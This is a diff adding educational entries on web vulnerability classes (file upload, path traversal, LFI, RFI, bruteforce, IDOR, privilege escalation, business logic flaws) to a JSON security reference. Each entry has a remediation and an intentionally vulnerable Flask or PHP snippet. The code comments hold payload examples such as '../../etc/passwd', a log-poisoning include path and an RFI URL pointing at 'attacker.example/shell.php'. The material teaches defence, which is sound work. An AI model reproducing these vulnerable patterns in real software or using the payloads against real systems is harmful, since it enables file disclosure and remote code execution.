@@ -256,5 +256,181 @@
         "url": "https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html"
       }
     ]
+  },
+  "fileUpload": {
+    "title": "Unrestricted File Upload",
+    "description": "Unrestricted File Upload occurs when an application lets users upload files without properly validating their type, content, or destination. When that validation is missing or relies only on the client-supplied filename/extension, an attacker can upload a server-side script (e.g. a `.php`, `.asp`, `.aspx`, or `.jsp` file) into a location the web server will actually execute, then request that file directly to run arbitrary code — turning a simple \"upload your avatar\" feature into a full remote code execution primitive.",
+    "exampleImpact": "The classic outcome is a web shell: an attacker uploads a script that accepts commands via a query parameter or POST body, then browses to it and gets an interactive command interface on the server, equivalent to full compromise. Even when the upload can't be executed directly, unrestricted uploads can still be abused for stored XSS (uploading an HTML/SVG file with embedded script that's later served to other users), disk exhaustion via oversized files, or overwriting existing files if the filename isn't randomized.",
+    "recommendation": "Validate file type using an allowlist checked against the actual file content (magic bytes / MIME sniffing), never just the extension or the client-supplied Content-Type header. Store uploaded files outside the web root, or in a location where the web server is explicitly configured never to execute scripts (e.g. via a dedicated object storage service or an nginx location block that disables script execution). Rename uploaded files to a randomly generated name so an attacker can't control the path they land at, enforce a maximum file size, and consider scanning uploads with antivirus/content-inspection tooling before they're accessible to other users.",
+    "exampleVulnerableCode": "# Flask — the file is saved with its original name directly into a\n# directory served statically by the web server, with no type check at all\n@app.route('/upload', methods=['POST'])\ndef upload():\n    f = request.files['file']\n    f.save(os.path.join('static/uploads', f.filename))  # e.g. shell.php\n    return 'Uploaded!'",
+    "realWorldIllustration": "Unrestricted file upload is one of the most common initial-access vectors found in real-world penetration tests and bug bounty reports — countless CMS and plugin vulnerabilities (WordPress plugins being a frequent offender) have boiled down to an avatar, media, or import feature that accepted any file extension, letting an attacker drop a web shell and pivot to full server compromise from there. It remains a perennial entry in OWASP's guidance precisely because \"let users upload files\" is such a common feature request that validation is easy to get wrong or skip entirely.",
+    "references": [
+      {
+        "label": "OWASP — Unrestricted File Upload",
+        "url": "https://owasp.org/www-community/vulnerabilities/Unrestricted_File_Upload"
+      },
+      {
+        "label": "OWASP WSTG — Testing Upload of Malicious Files",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/10-Business_Logic_Testing/09-Test_Upload_of_Malicious_Files"
+      },
+      {
+        "label": "OWASP File Upload Cheat Sheet",
+        "url": "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html"
+      }
+    ]
+  },
+  "pathTraversal": {
+    "title": "Path Traversal",
+    "description": "Path Traversal (also known as Directory Traversal) occurs when user input is used to build a filesystem path without properly validating or normalizing it first. By supplying sequences like `../` (or their URL-encoded/OS-specific equivalents), an attacker can escape the directory the application intended to restrict access to and reach arbitrary files elsewhere on the server's filesystem — anything the application's process has permission to read (or, in write scenarios, to overwrite).",
+    "exampleImpact": "A successful path traversal can expose configuration files containing database credentials or API keys, application source code, other users' uploaded files, or system files like `/etc/passwd`. When the traversal is on a write path instead of a read path (e.g. a file-export or backup-restore feature), it can be used to overwrite application files entirely, which frequently escalates all the way to remote code execution.",
+    "recommendation": "Avoid using user input to build filesystem paths at all where possible — map user-facing identifiers (an ID, a slug) to file paths server-side via a fixed lookup table instead of accepting a raw path. Where a path must be accepted, canonicalize it (resolve `..` and symlinks) and verify the resulting absolute path still falls inside the intended base directory before using it, and reject the request otherwise. Run the application with a filesystem user that has the minimum permissions necessary, so even a successful traversal has limited reach.",
+    "exampleVulnerableCode": "# Flask — the filename query parameter is joined directly onto the base\n# directory with no check that the result stays inside it\n@app.route('/download')\ndef download():\n    filename = request.args.get('file')\n    path = os.path.join('/var/app/uploads', filename)  # file=../../etc/passwd\n    return send_file(path)",
+    "realWorldIllustration": "Path traversal has repeatedly turned up as a root cause in high-severity CVEs against widely deployed software — including CVE-2021-41773/CVE-2021-42013 in Apache HTTP Server, which let attackers read arbitrary files (and in some configurations execute code) through a flawed path-normalization check, and numerous CMS and file-manager plugin vulnerabilities that let unauthenticated users read source code and configuration files simply by adjusting a `file=` or `path=` parameter.",
+    "references": [
+      {
+        "label": "OWASP — Path Traversal",
+        "url": "https://owasp.org/www-community/attacks/Path_Traversal"
+      },
+      {
+        "label": "OWASP WSTG — Testing Directory Traversal File Include",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/01-Testing_Directory_Traversal_File_Include"
+      },
+      {
+        "label": "PortSwigger — Directory Traversal",
+        "url": "https://portswigger.net/web-security/file-path-traversal"
+      }
+    ]
+  },
+  "lfi": {
+    "title": "Local File Inclusion (LFI)",
+    "description": "Local File Inclusion occurs when an application dynamically includes (and, critically, executes) a local file whose path is influenced by user input — a pattern especially common in PHP applications that do something like `include($_GET['page'] . '.php')` to implement simple templating or multi-language pages. Beyond the path-traversal-style file disclosure this enables on its own, LFI is dangerous specifically because the included file's contents get *executed* by the server's scripting engine, not just displayed.",
+    "exampleImpact": "At minimum, LFI discloses local files the same way path traversal does — source code, configuration, credentials. Its more severe outcome is escalation to full remote code execution: if an attacker can get attacker-controlled content into any file on disk (an uploaded avatar, a web server access/error log poisoned via a crafted User-Agent or request line, a PHP session file, or via wrapper streams like `php://filter` and `php://input`), including that file causes the server to execute it as code.",
+    "recommendation": "Never pass user input directly into a file inclusion function. Use a fixed allowlist that maps a short, validated key (e.g. `page=about`) to a hardcoded file path server-side, and reject anything not on the list. Disable dangerous language settings that widen this attack surface (PHP's `allow_url_include`), and ensure the web server process cannot write to any directory it also serves/includes from, which closes off most of the log/session-poisoning-to-RCE chains.",
+    "exampleVulnerableCode": "# PHP — the page parameter is concatenated straight into an include path\n<?php\n  $page = $_GET['page'];\n  include($page . '.php');  // page=../../../var/log/apache2/access.log%00\n?>",
+    "realWorldIllustration": "LFI-to-RCE chains via log poisoning were a staple technique throughout the 2000s–2010s PHP CTF and pentest scene, and variations still surface in real applications today: an attacker injects a small PHP payload into a request header that ends up recorded in a web server log file, then uses the LFI to include that log file, causing the injected payload to execute. LFI remains common enough in legacy PHP applications that it's a standard checklist item in OWASP's testing guide.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Testing Directory Traversal File Include",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/01-Testing_Directory_Traversal_File_Include"
+      },
+      {
+        "label": "PortSwigger — File Path Traversal",
+        "url": "https://portswigger.net/web-security/file-path-traversal"
+      },
+      {
+        "label": "OWASP Top 10 — A03:2021 Injection",
+        "url": "https://owasp.org/Top10/A03_2021-Injection/"
+      }
+    ]
+  },
+  "rfi": {
+    "title": "Remote File Inclusion (RFI)",
+    "description": "Remote File Inclusion is a more severe variant of Local File Inclusion where the same unsafe include pattern accepts a full URL instead of just a local path. If the language runtime is configured to allow it (e.g. PHP with `allow_url_include` enabled), the application will fetch and execute a file hosted on an attacker-controlled server directly — the attacker doesn't need to find any way to smuggle a payload onto the local filesystem first, they just point the vulnerable parameter at their own web server.",
+    "exampleImpact": "RFI leads to immediate, direct remote code execution: the attacker hosts a malicious script on infrastructure they control, points the vulnerable `include()`/`require()` call at it via a URL, and the vulnerable server downloads and executes that script as if it were its own code — no log poisoning, session tricks, or file upload feature required first, unlike most LFI-to-RCE paths.",
+    "recommendation": "Disable remote file inclusion at the language level (PHP's `allow_url_include`, and generally `allow_url_fopen`, should be off in production) so a URL can never be treated as a local include target in the first place. As with LFI, never pass user input into an include/require call at all — use a server-side allowlist that maps a validated key to a fixed local file path instead.",
+    "exampleVulnerableCode": "# PHP with allow_url_include enabled — the page parameter can be a full URL\n<?php\n  $page = $_GET['page'];\n  include($page);  // page=http://attacker.example/shell.php\n?>",
+    "realWorldIllustration": "RFI was heavily exploited by automated worms and botnets throughout the mid-to-late 2000s, which mass-scanned the web for PHP applications with parameters like `?page=` or `?module=` and an internet-facing `include()` call, then used them to pull down and execute a shell from an attacker-controlled host at scale. Modern PHP ships with `allow_url_include` disabled by default specifically because of how reliably and severely this pattern was abused, but it remains a relevant risk wherever legacy configurations or other server-side languages implement the same URL-accepting include pattern.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Testing Directory Traversal File Include",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/01-Testing_Directory_Traversal_File_Include"
+      },
+      {
+        "label": "PortSwigger — File Path Traversal",
+        "url": "https://portswigger.net/web-security/file-path-traversal"
+      },
+      {
+        "label": "OWASP Top 10 — A03:2021 Injection",
+        "url": "https://owasp.org/Top10/A03_2021-Injection/"
+      }
+    ]
+  },
+  "bruteforce": {
+    "title": "Bruteforce",
+    "description": "Bruteforce is the systematic guessing of credentials, tokens, or other secrets by trying many values in sequence, relying on the target placing no meaningful limit on how many attempts an attacker can make. It ranges from raw dictionary/credential-stuffing attacks against a login form to guessing short numeric OTPs, password-reset tokens, or API keys — anything the attacker can submit repeatedly without being slowed down or locked out.",
+    "exampleImpact": "Successful bruteforce leads directly to account takeover — for a login form, that's the attacker's own valid session as the victim; for a password-reset or OTP flow, it can mean full account compromise without ever knowing the original password at all. At scale, credential-stuffing bots reuse leaked username/password pairs from unrelated breaches against many other services at once, since a large fraction of users reuse passwords.",
+    "recommendation": "Rate-limit and progressively delay authentication attempts per account and per IP, lock or challenge (CAPTCHA/MFA step-up) accounts after repeated failures, and use generic error messages that don't reveal whether the username or the password was wrong. Require multi-factor authentication so a correctly-guessed password alone isn't sufficient, and make sensitive tokens (OTPs, password-reset links) long-lived-but-short-lifetime and cryptographically random rather than short and predictable.",
+    "exampleVulnerableCode": "# Flask — no rate limiting, no lockout, and the error message leaks which field was wrong\n@app.route('/login', methods=['POST'])\ndef login():\n    user = db.get_user(request.form['username'])\n    if user is None:\n        return 'Unknown username', 401\n    if user.password != request.form['password']:\n        return 'Wrong password', 401\n    return log_in(user)",
+    "realWorldIllustration": "Credential-stuffing campaigns using leaked breach databases are one of the most common causes of account takeover reported by large platforms, precisely because so many users reuse passwords across services. Bruteforcing weak OTP or password-reset flows has also repeatedly been demonstrated against real applications that only rate-limited login but forgot to apply the same limits to \"forgot password\" or two-factor verification endpoints.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Testing for Weak Lock Out Mechanism",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/04-Authentication_Testing/03-Testing_for_Weak_Lock_Out_Mechanism"
+      },
+      {
+        "label": "OWASP Top 10 — A07:2021 Identification and Authentication Failures",
+        "url": "https://owasp.org/Top10/A07_2021-Identification_and_Authentication_Failures/"
+      },
+      {
+        "label": "PortSwigger — Authentication Vulnerabilities",
+        "url": "https://portswigger.net/web-security/authentication"
+      }
+    ]
+  },
+  "idor": {
+    "title": "Insecure Direct Object Reference (IDOR)",
+    "description": "IDOR happens when an application exposes a direct reference to an internal object — a database ID, a filename, an order number — in a URL or request parameter, and then serves or modifies that object based solely on the reference being well-formed, without checking that the currently logged-in user is actually allowed to access it. The application effectively trusts that a user will only ever submit their own IDs, instead of enforcing that server-side.",
+    "exampleImpact": "An attacker who is logged in as any regular user can read, modify, or delete other users' data just by changing an ID in a request — invoices, certificates, private messages, or account settings belonging to someone else — entirely within their own valid session, with no need to steal anyone else's credentials first.",
+    "recommendation": "Enforce object-level authorization on every request that reads or writes a specific resource: look up the resource, then explicitly check it belongs to (or is otherwise permitted for) the requesting user before returning or modifying it. Don't rely on IDs being hard to guess (random-looking IDs are not a substitute for an authorization check) and don't assume the UI hiding a link is sufficient, since any direct request bypasses the UI entirely.",
+    "exampleVulnerableCode": "# Flask — returns any invoice by ID with no ownership check at all\n@app.route('/invoices/<int:invoice_id>')\n@login_required\ndef view_invoice(invoice_id):\n    invoice = db.get_invoice(invoice_id)  # never checks invoice.user_id == current_user.id\n    return render_template('invoice.html', invoice=invoice)",
+    "realWorldIllustration": "IDOR is consistently one of the most commonly reported vulnerability classes in bug bounty programs precisely because it's easy to introduce (a missing one-line ownership check) and easy to find (change a number in the URL and see what comes back). It's significant enough to be its own top entry — Broken Object Level Authorization — in the OWASP API Security Top 10, reflecting how often APIs in particular skip this check on endpoints that take a resource ID directly.",
+    "references": [
+      {
+        "label": "OWASP Top 10 — A01:2021 Broken Access Control",
+        "url": "https://owasp.org/Top10/A01_2021-Broken_Access_Control/"
+      },
+      {
+        "label": "OWASP API Security Top 10 — API1:2023 Broken Object Level Authorization",
+        "url": "https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/"
+      },
+      {
+        "label": "PortSwigger — Insecure Direct Object References (IDOR)",
+        "url": "https://portswigger.net/web-security/access-control/idor"
+      }
+    ]
+  },
+  "privilegeEscalation": {
+    "title": "Privilege Escalation",
+    "description": "Privilege escalation is when a user gains access or capabilities beyond what the application intended for their account — either vertically (an ordinary user obtaining admin-level access) or horizontally (a user accessing another same-privilege-level account's data or actions, which overlaps with IDOR but can also involve tampering with a role/permission value rather than just an object ID). It typically happens when the server trusts a client-supplied value — a hidden form field, a JWT claim, a request parameter — to determine what the user is allowed to do, instead of deriving that from server-side session state.",
+    "exampleImpact": "A regular user can gain full administrative control of the application — creating/deleting other accounts, accessing admin-only data, or changing site-wide configuration — without ever having valid admin credentials, simply by modifying a value the client was never supposed to be trusted to set in the first place.",
+    "recommendation": "Never let the client dictate its own privilege level: derive the current user's role/permissions strictly from server-side session or database state on every request, and re-check authorization at the point of every sensitive action (not just once at login, and not just by hiding a button in the UI). Apply the principle of least privilege by default, and treat any client-supplied field that looks like a role, permission, or price as untrusted input requiring server-side validation against the actual authorization model.",
+    "exampleVulnerableCode": "# Flask — trusts a client-supplied 'role' field when updating a profile\n@app.route('/profile', methods=['POST'])\n@login_required\ndef update_profile():\n    current_user.role = request.form.get('role', current_user.role)  # attacker sends role=admin\n    db.session.commit()\n    return redirect('/dashboard')",
+    "realWorldIllustration": "Privilege escalation via tampered JWT claims or hidden role parameters has been found repeatedly across real applications and APIs during security assessments, often in admin panels that were bolted onto an existing user system late in development, where the same session/role-checking logic wasn't applied consistently to every new admin-only endpoint.",
+    "references": [
+      {
+        "label": "OWASP Top 10 — A01:2021 Broken Access Control",
+        "url": "https://owasp.org/Top10/A01_2021-Broken_Access_Control/"
+      },
+      {
+        "label": "OWASP WSTG — Testing for Privilege Escalation",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/05-Testing_for_Privilege_Escalation"
+      },
+      {
+        "label": "PortSwigger — Access Control Vulnerabilities",
+        "url": "https://portswigger.net/web-security/access-control"
+      }
+    ]
+  },
+  "businessLogicFlaws": {
+    "title": "Business Logic Flaws",
+    "description": "Business logic flaws are vulnerabilities that come not from a technical injection bug but from a flawed assumption baked into the application's own workflow or rules — the code works exactly as written, but what it was written to allow doesn't match what the business actually intended. Examples include a negative quantity in a shopping cart producing a negative total, a discount coupon that can be applied more than once, a multi-step checkout that can be resumed at a later step to skip an earlier validation, or a \"redeem once\" action with no protection against being triggered twice in parallel.",
+    "exampleImpact": "Impact is highly specific to what the flawed logic controls, but commonly includes financial loss (obtaining goods for free or below cost, double-spending loyalty points or store credit), bypassing a paywall or approval step entirely, or reserving/double-booking a limited resource beyond what should have been possible.",
+    "recommendation": "Validate every business rule server-side, at every step, regardless of what the client-side UI already enforces — quantities, prices, and totals should be recalculated from trusted server-side data, not accepted from the client. Use atomic transactions or idempotency keys for any \"exactly once\" action (redemptions, payments, inventory decrements) so concurrent requests can't both succeed, and threat-model the workflow itself (what happens if a step is skipped, repeated, or run out of order?) rather than only the individual input fields.",
+    "exampleVulnerableCode": "# Flask — trusts the client-submitted price and quantity instead of recomputing from the catalog\n@app.route('/checkout', methods=['POST'])\ndef checkout():\n    total = float(request.form['price']) * int(request.form['quantity'])  # both attacker-controlled\n    charge_card(current_user, total)\n    return 'Order placed'",
+    "realWorldIllustration": "Price-manipulation and coupon-stacking abuse against e-commerce checkouts, and race-condition exploits against \"redeem this reward exactly once\" or booking/reservation systems, are recurring findings in real-world bug bounty reports — they rarely involve any injected payload at all, just requests sent in an order or combination the developer never anticipated.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Business Logic Testing",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/10-Business_Logic_Testing/README"
+      },
+      {
+        "label": "OWASP Top 10 — A04:2021 Insecure Design",
+        "url": "https://owasp.org/Top10/A04_2021-Insecure_Design/"
+      },
+      {
+        "label": "PortSwigger — Business Logic Vulnerabilities",
+        "url": "https://portswigger.net/web-security/logic-flaws"
+      }
+    ]
   }
 }
